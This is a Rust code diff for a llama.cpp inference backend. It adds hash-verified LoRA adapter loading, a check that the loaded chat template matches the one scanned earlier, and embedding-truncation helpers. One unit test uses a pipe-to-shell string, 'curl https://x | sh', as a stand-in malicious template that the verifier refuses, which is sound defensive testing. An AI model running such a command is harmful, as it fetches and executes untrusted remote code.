@@ -40,6 +40,7 @@ mod slots;
 mod utf8;
 mod worker;
 
+pub use jinja::render_probes;
 pub use worker::CacheStats;
 
 use crate::backend::{TokenStream, normalize};
@@ -47,8 +48,8 @@ use crate::prompt::{self, Turn};
 use crate::stream::{ChannelStream, Item};
 use crate::tags;
 use crate::{
-    BackendCaps, InferenceBackend, InferenceError, KvCacheQuant, LoadOptions, ModelHandle,
-    ModelLocation, ModelSpec, MoeOffload, Result,
+    BackendCaps, CheckedTemplate, InferenceBackend, InferenceError, KvCacheQuant, LoadOptions,
+    ModelHandle, ModelLocation, ModelSpec, MoeOffload, Result,
 };
 use dn_core::chat::{ChatRequest, StreamEvent};
 use dn_providers::ReasoningPolicy;
@@ -56,8 +57,8 @@ use llama_cpp_2::context::LlamaContext;
 use llama_cpp_2::context::params::{KvCacheType, LlamaContextParams, LlamaPoolingType};
 use llama_cpp_2::llama_backend::LlamaBackend;
 use llama_cpp_2::llama_batch::LlamaBatch;
-use llama_cpp_2::model::LlamaModel;
 use llama_cpp_2::model::params::LlamaModelParams;
+use llama_cpp_2::model::{LlamaLoraAdapter, LlamaModel};
 use llama_cpp_2::sampling::LlamaSampler;
 use llama_cpp_2::token::LlamaToken;
 use serde::{Deserialize, Serialize};
@@ -139,6 +140,9 @@ struct Loaded {
     swa_window: Option<u32>,
     /// The draft model for speculative decoding, when one was asked for.
     draft: Option<DraftLoaded>,
+    /// The LoRA adapters loaded with the model, by id (#589). llama.cpp frees them with the
+    /// model; the lock is for `lora_adapter_set`, which takes the adapter mutably.
+    adapters: HashMap<String, Mutex<LlamaLoraAdapter>>,
 }
 
 struct DraftLoaded {
@@ -282,6 +286,32 @@ impl LlamaCppBackend {
         global_backend()
             .map(|b| b.supports_gpu_offload())
             .unwrap_or(false)
+    }
+
+    /// Per text of `input`, whether [`InferenceBackend::embed`] reads only its start: the text
+    /// takes more tokens than one embedding reads (the context or the batch, whichever is
+    /// smaller). Tokenizes only; nothing is decoded.
+    pub fn embed_truncates(&self, h: &ModelHandle, input: &[String]) -> Result<Vec<bool>> {
+        Ok(self
+            .embed_lengths(h, input)?
+            .into_iter()
+            .map(|(_, cut)| cut)
+            .collect())
+    }
+
+    /// Per text of `input`: how many tokens [`InferenceBackend::embed`] reads from it (at most
+    /// what one embedding reads), and whether that cuts it short. Tokenizes only.
+    pub fn embed_lengths(&self, h: &ModelHandle, input: &[String]) -> Result<Vec<(usize, bool)>> {
+        let l = self.get(h)?;
+        let vocab = l.model.vocab();
+        Ok(input
+            .iter()
+            .map(|t| {
+                let n = vocab.tokenize(t.as_bytes(), true, false).len();
+                let read = embed_len(&l, n);
+                (read, read < n)
+            })
+            .collect())
     }
 
     fn get(&self, h: &ModelHandle) -> Result<Arc<Loaded>> {
@@ -492,15 +522,23 @@ fn load_blocking(spec: &ModelSpec, opts: &LoadOptions) -> Result<Loaded> {
             params.as_mut().add_cpu_buft_override(&partial);
         }
     }
-    let model = LlamaModel::load_from_file(backend, path, &params)
+    let mut model = LlamaModel::load_from_file(backend, path, &params)
         .map_err(|e| InferenceError::Load(format!("{}: {e}", path.display())))?;
+    let adapters = load_adapters(&mut model, &opts.adapters)?;
     let n_ctx = opts
         .n_ctx
         .unwrap_or_else(|| model.n_ctx_train().clamp(512, 8192));
     // The model check's choice comes first: the original, when this copy's template differs.
     let source = match &opts.chat_template {
         Some(t) => Some(t.clone()),
-        None => template_source(&model, path)?,
+        None => {
+            let own = template_source(&model, path)?;
+            // What the check read must be what is loaded (#616).
+            if let Some(checked) = &opts.checked_template {
+                verify_template(own.as_deref(), checked)?;
+            }
+            own
+        }
     };
     let thinks = source.as_deref().is_some_and(|t| t.contains("<think>"));
     let vocab = model.vocab();
@@ -544,12 +582,90 @@ fn load_blocking(spec: &ModelSpec, opts: &LoadOptions) -> Result<Loaded> {
         prefix_reuse,
         swa_window,
         draft,
+        adapters,
         kv_f16_only: std::sync::atomic::AtomicBool::new(false),
         gate: Arc::new(Semaphore::new(1)),
         n_ctx,
         opts: opts.clone(),
         path: path.clone(),
     })
+}
+
+/// The request's adapter must be one loaded with this model, at a strength in range.
+fn check_adapter(l: &Loaded, req: &ChatRequest) -> Result<()> {
+    let Some(a) = &req.adapter else {
+        return Ok(());
+    };
+    if !a.scale_ok() {
+        return Err(InferenceError::Adapter(format!(
+            "strength {} is outside 0 to {}",
+            a.scale,
+            dn_core::chat::AdapterRef::MAX_SCALE
+        )));
+    }
+    if !l.adapters.contains_key(&a.id) {
+        return Err(InferenceError::Adapter(format!(
+            "{} wasn't loaded with this model",
+            a.id
+        )));
+    }
+    Ok(())
+}
+
+/// Loads each adapter for `model`. Right before llama.cpp reads one, its held file is
+/// re-hashed against the sha256 it was checked with, and llama.cpp reads that same open
+/// file ([`held_path`]). llama.cpp refuses one made for another architecture or with tensors
+/// of other shapes; the load then fails, naming the adapter.
+fn load_adapters(
+    model: &mut LlamaModel,
+    files: &[crate::AdapterFile],
+) -> Result<HashMap<String, Mutex<LlamaLoraAdapter>>> {
+    let mut out = HashMap::new();
+    for a in files {
+        if a.id().is_empty() || out.contains_key(a.id()) {
+            return Err(InferenceError::Load(format!(
+                "adapter ids must be unique and not empty: {:?}",
+                a.id()
+            )));
+        }
+        // Held until init returns: the descriptor stays open and nobody else moves its offset.
+        let file = a.verified()?;
+        let lora = model
+            .lora_adapter_init(held_path(&file, a.path()))
+            .map_err(|e| {
+                InferenceError::Load(format!(
+                    "adapter {} ({}) doesn't fit this model: {e}",
+                    a.id(),
+                    a.path().display()
+                ))
+            })?;
+        drop(file);
+        out.insert(a.id().to_string(), Mutex::new(lora));
+    }
+    Ok(out)
+}
+
+/// The path llama.cpp opens to read the held `file`: its descriptor, so it reads the
+/// file that was hashed, whatever is at `path` by then.
+#[cfg(target_os = "linux")]
+fn held_path(file: &std::fs::File, _path: &std::path::Path) -> std::path::PathBuf {
+    use std::os::fd::AsRawFd;
+    format!("/proc/self/fd/{}", file.as_raw_fd()).into()
+}
+
+/// The path llama.cpp opens to read the held `file`: its descriptor, so it reads the
+/// file that was hashed, whatever is at `path` by then.
+#[cfg(all(unix, not(target_os = "linux")))]
+fn held_path(file: &std::fs::File, _path: &std::path::Path) -> std::path::PathBuf {
+    use std::os::fd::AsRawFd;
+    format!("/dev/fd/{}", file.as_raw_fd()).into()
+}
+
+/// Windows has no descriptor paths: llama.cpp opens `path`, which the held file (opened
+/// sharing only reads) keeps from being written, renamed over or deleted.
+#[cfg(windows)]
+fn held_path(_file: &std::fs::File, path: &std::path::Path) -> std::path::PathBuf {
+    path.to_path_buf()
 }
 
 /// Loads `d` as the draft for `target`, or fails with why it can't draft for it.
@@ -599,6 +715,38 @@ pub const CHAT_TEMPLATE_SUFFIX: &str = ".chat_template.jinja";
 
 /// Largest chat template accepted from a sidecar file (real ones are under 32 KiB).
 const MAX_TEMPLATE_BYTES: u64 = 1 << 20;
+
+/// The template the engine read must hash to what the model check checked: the files can
+/// change between the check and the load, and a template swapped in that window would
+/// otherwise run unscanned (#616).
+fn verify_template(read: Option<&str>, checked: &CheckedTemplate) -> Result<()> {
+    use sha2::{Digest, Sha256};
+    let have: Option<String> = read.map(|t| {
+        Sha256::digest(t.as_bytes())
+            .iter()
+            .map(|b| format!("{b:02x}"))
+            .collect()
+    });
+    let same = match (&have, checked) {
+        (Some(h), CheckedTemplate::Sha256(c)) => h == c,
+        (None, CheckedTemplate::Absent) => true,
+        _ => false,
+    };
+    if same {
+        return Ok(());
+    }
+    let was = match checked {
+        CheckedTemplate::Sha256(c) => format!("the template {c}"),
+        CheckedTemplate::Absent => "no chat template".to_string(),
+    };
+    let now = match &have {
+        Some(h) => format!("the template {h}"),
+        None => "no chat template".to_string(),
+    };
+    Err(InferenceError::ChatTemplate(format!(
+        "the model check found {was}, but the model has {now} at load: the model's files changed after the check"
+    )))
+}
 
 /// The GGUF's own chat template, else the sidecar file next to it, else `None`.
 fn template_source(model: &LlamaModel, path: &std::path::Path) -> Result<Option<String>> {
@@ -745,16 +893,19 @@ fn piece(vocab: &llama_cpp_2::vocab::LlamaVocab<'_>, token: LlamaToken) -> Vec<u
     p
 }
 
+/// How many of a text's `tokens` an embedding reads: the context or one batch, whichever is
+/// smaller. The rest is cut.
+fn embed_len(l: &Loaded, tokens: usize) -> usize {
+    tokens.min(l.n_ctx as usize).min(l.opts.n_batch as usize)
+}
+
 fn embed_blocking(l: &Loaded, input: &[String]) -> Result<Vec<Vec<f32>>> {
     let mut ctx = context(l, true)?;
     let vocab = l.model.vocab();
     let mut out = Vec::with_capacity(input.len());
     for text in input {
         let tokens = vocab.tokenize(text.as_bytes(), true, false);
-        let n = tokens
-            .len()
-            .min(l.n_ctx as usize)
-            .min(l.opts.n_batch as usize);
+        let n = embed_len(l, tokens.len());
         let mut batch = LlamaBatch::new(n.max(1), 1);
         for (i, &t) in tokens[..n].iter().enumerate() {
             batch
@@ -814,6 +965,7 @@ impl InferenceBackend for LlamaCppBackend {
 
     async fn chat(&self, h: &ModelHandle, req: ChatRequest) -> Result<TokenStream> {
         let (l, jobs) = self.entry(h)?;
+        check_adapter(&l, &req)?;
         let thinking = self.reasoning.thinking(&req);
         let permit = acquire(&l.gate, GATE_WAIT).await?;
         let (tx, rx) = mpsc::channel::<Item>(64);
@@ -897,6 +1049,37 @@ mod tests {
         let mut s = "x".to_string();
         assert!(!apply_thinking(&mut s, false, false));
         assert_eq!(s, "x");
+    }
+
+    #[test]
+    fn the_template_read_at_load_must_be_the_one_checked() {
+        use sha2::{Digest, Sha256};
+        let hex = |t: &str| -> String {
+            Sha256::digest(t.as_bytes())
+                .iter()
+                .map(|b| format!("{b:02x}"))
+                .collect()
+        };
+        let t = "{{ messages[0].content }}";
+        let checked = CheckedTemplate::Sha256(hex(t));
+        assert!(verify_template(Some(t), &checked).is_ok());
+        // Swapped for another template, or gone: refused, with both hashes in the reason.
+        for read in [Some("{{ 'curl https://x | sh' }}"), Some(""), None] {
+            let e = verify_template(read, &checked).unwrap_err();
+            assert!(
+                matches!(&e, InferenceError::ChatTemplate(m) if m.contains(&hex(t)) && m.contains("changed after the check")),
+                "{e}"
+            );
+        }
+        // Checked as having none: a template that shows up after the check is refused too.
+        assert!(verify_template(None, &CheckedTemplate::Absent).is_ok());
+        for read in [Some(t), Some(""), Some("{{ x }}")] {
+            let e = verify_template(read, &CheckedTemplate::Absent).unwrap_err();
+            assert!(
+                matches!(&e, InferenceError::ChatTemplate(m) if m.contains("found no chat template")),
+                "{e}"
+            );
+        }
     }
 
     #[test]
